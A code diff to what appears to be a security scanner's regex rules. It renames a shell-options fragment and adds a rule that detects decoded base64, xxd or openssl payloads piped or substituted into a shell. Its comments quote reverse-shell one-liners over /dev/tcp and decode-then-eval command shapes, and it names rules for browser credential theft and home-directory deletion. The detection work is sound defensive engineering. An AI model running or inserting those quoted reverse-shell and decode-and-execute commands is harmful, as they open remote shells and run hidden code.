@@ -82,7 +82,7 @@ _WORD_END: Final = r"(?![\w-])"
 _SHELL_NAME: Final = r"(?:ba|da|a|k|z|c|tc)?sh"
 _SHELL: Final = _NAME_START + _SHELL_NAME + _WORD_END
 # at most three options of a command, each a dash and letters (`-i`, `-li`)
-_OPTIONS: Final = r"(?:[ \t]++-[A-Za-z]++){0,3}"
+_SHELL_OPTIONS: Final = r"(?:[ \t]++-[A-Za-z]++){0,3}"
 # the blanks between a word and a redirect, or none: `-i>&` is an option and a redirect, and so is
 # `<&3>&3` two redirects, because a redirect operator ends the word before it
 _BLANKS: Final = r"[ \t]*+"
@@ -115,10 +115,10 @@ _CONNECTOR: Final = _NAME_START + r"(?:nc|ncat|netcat|telnet|openssl[ \t]++s_cli
 # and a command line is one line: a gap between two words never crosses a line break
 REVERSE_SHELL: Final = (
     # 0: a shell whose streams are a socket device: `bash -i >& /dev/tcp/H/P 0>&1`
-    _SHELL + _OPTIONS + _BLANKS + _REDIRECT + _BLANKS + _SOCKET_DEVICE,
+    _SHELL + _SHELL_OPTIONS + _BLANKS + _REDIRECT + _BLANKS + _SOCKET_DEVICE,
     # 1: a shell whose input and output are the same descriptor, which is not a standard stream:
     # `sh -i <&3 >&3 2>&3`
-    _SHELL + _OPTIONS + _BLANKS + _FROM_DESCRIPTOR + _BLANKS + _TO_DESCRIPTOR,
+    _SHELL + _SHELL_OPTIONS + _BLANKS + _FROM_DESCRIPTOR + _BLANKS + _TO_DESCRIPTOR,
     # 2: a descriptor opened on a socket device with exec, then a shell on it or a loop that runs
     # what it reads: `exec 5<>/dev/tcp/H/P; ... do $line 2>&5 >&5; done`
     (
@@ -127,7 +127,7 @@ REVERSE_SHELL: Final = (
         + _SOCKET_DEVICE
         + r"[^\n]{0,120}?(?:"
         + _SHELL
-        + _OPTIONS
+        + _SHELL_OPTIONS
         + _BLANKS
         + r"[0-9]?<&[0-9]|\bdo[ \t]++\$\{?\w++\}?"
         + _BLANKS
@@ -208,10 +208,90 @@ DESTRUCTIVE_HOME: Final = (
     + _TARGET_END,
 )
 
+# --- a decoded payload that runs (SCAN-EXEC-001) ----------------------------------------------
+
+# The shell pieces of the EXEC_001 patterns of `rules.patterns` (its private `_RUNNER`, `_PATH`,
+# `_LAUNCHER`, `_OPTIONS`, `_TEE_HOPS` and `_NOT_JSON_TOOL`), copied because that module imports
+# this one; `tests/security/test_patterns_b1_golden.py` holds each copy equal to its original, so
+# a program that the download rule reads is read here too, and the two cannot drift apart.
+_RUNNER: Final = r"(?:(?:ba|z|da|k)?sh|python[0-9.]*|node|perl|ruby|php)"
+_PATH: Final = r"(?:[\w.~${}-]*+/)*+"
+_LAUNCHER: Final = (
+    r"(?:" + _PATH + r"(?:sudo|env)(?:\s++(?:(?-i:-[ughprtTUCDR])\s++\S++|-[\w-]++(?:=\S++)?+|"
+    r"[A-Za-z_]\w*+=\S*+))*+\s++){0,2}"
+)
+_OPTIONS: Final = r"(?:\s++-[\w-]++){0,3}+"
+_TEE_HOPS: Final = r"(?:tee(?:\s++[^\s|;&]++){0,5}+\s*+\|\s*+){0,2}+"
+_NOT_JSON_TOOL: Final = r"(?!python[0-9.]*+\s+-m\s+json\.tool\s*(?:$|[;&)>#]|\x22\s*(?:[,}\]]|$)))"
+
+# A decoder is a command word and its decode flag, up to 40 characters apart, none of which ends
+# a command or a substitution: `base64 -d`, `-D`, a cluster of options that holds a `d`
+# (`-di`) or `--decode`; `xxd` with `-r` (alone or in a cluster: `-rp`, `-pr`) or `-revert`, the
+# letter case of the flag exact (`-R` is a colour); `openssl enc` with `-d` (`openssl base64 -d` is
+# read as `base64`, the name of the program being a word of its own).
+# The group is atomic, so a command is read at its first flag and the cost stays linear. A
+# decompressor (`gunzip`, `zcat`, `unzip -p`) is not a decoder here: `zcat data.gz | python3
+# report.py` is how data is read.
+_DECODE_GAP: Final = r"[^\n|;&)`]{0,40}?"
+_BASE64_FLAG: Final = r"(?:-[A-Za-z]{0,3}[dD][A-Za-z]{0,6}|--decode)(?![\w-])"
+_XXD_FLAG: Final = r"-(?:[A-Za-z]{0,3}(?-i:r)[A-Za-z]{0,3}|revert)(?![\w-])"
+_OPENSSL_FLAG: Final = r"-d(?![\w-])"
+_DECODER: Final = (
+    _NAME_START
+    + r"(?:base64\b(?>"
+    + _DECODE_GAP
+    + r"\s"
+    + _BASE64_FLAG
+    + r")|xxd\b(?>"
+    + _DECODE_GAP
+    + r"\s"
+    + _XXD_FLAG
+    + r")|openssl\s++enc\b(?>"
+    + _DECODE_GAP
+    + r"\s"
+    + _OPENSSL_FLAG
+    + r"))"
+)
+
+# What the decoded text is handed to, in the three shapes of EXEC_001: [0] a pipe, with what the
+# download rule allows between the pipe and the program (a `tee`, `sudo` or `env` with options, a
+# path) and the same pass over `python -m json.tool`, which pretty-prints what it reads; [1] a
+# command substitution (a quote, `$(` or a backquote) that the program runs: `eval "$(...)"`,
+# `bash -c "$(...)"`; [2] a process substitution that the program reads: `bash <(...)`,
+# `source <(...)`, `. <(...)`. Each is bounded (200 characters between the decoder and the pipe or
+# the end of the substitution) and the tail of [0] is possessive.
+EXEC_001_DECODE: Final = (
+    r"(?i)"
+    + _DECODER
+    + r"[^\n|;&]{0,200}+\|\s*+"
+    + _TEE_HOPS
+    + _LAUNCHER
+    + _PATH
+    + _NOT_JSON_TOOL
+    + _RUNNER
+    + r"\b",
+    r"(?i)"
+    + _NAME_START
+    + r"(?:eval|"
+    + _RUNNER
+    + _OPTIONS
+    + r")\s++\\?+[\"']?+(?:\$\([^\n)]{0,200}?|`[^\n`]{0,200}?)"
+    + _DECODER,
+    r"(?i)(?:"
+    + _NAME_START
+    + r"(?:source|"
+    + _RUNNER
+    + r")|(?<![^\s;&|(`\x22\x27])\.)"
+    + _OPTIONS
+    + r"\s*+(?:<\s*+)?<\([^\n)]{0,200}?"
+    + _DECODER,
+)
+
 B1_SOURCES: Final[Mapping[str, tuple[str, ...]]] = MappingProxyType(
     {
         "CRED_001_BROWSER": (CRED_001_BROWSER,),
         "REVERSE_SHELL": REVERSE_SHELL,
         "DESTRUCTIVE_HOME": DESTRUCTIVE_HOME,
+        "EXEC_001_DECODE": EXEC_001_DECODE,
     }
 )
